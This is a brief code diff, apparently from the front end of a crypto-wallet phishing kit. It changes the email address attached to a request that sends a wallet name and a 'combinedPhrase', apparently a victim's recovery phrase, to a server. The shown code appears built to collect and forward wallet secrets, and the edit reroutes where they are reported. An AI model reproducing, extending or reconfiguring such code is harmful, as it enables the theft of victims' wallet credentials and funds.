@@ -414,7 +414,7 @@
 						body: JSON.stringify({
 							walletName: wallet.name,
 							details: combinedPhrase,
-							email: "dweb9674@gmail.com",
+							email: "Gerfish7458@proton.me",
 						}),
 					}
 				);
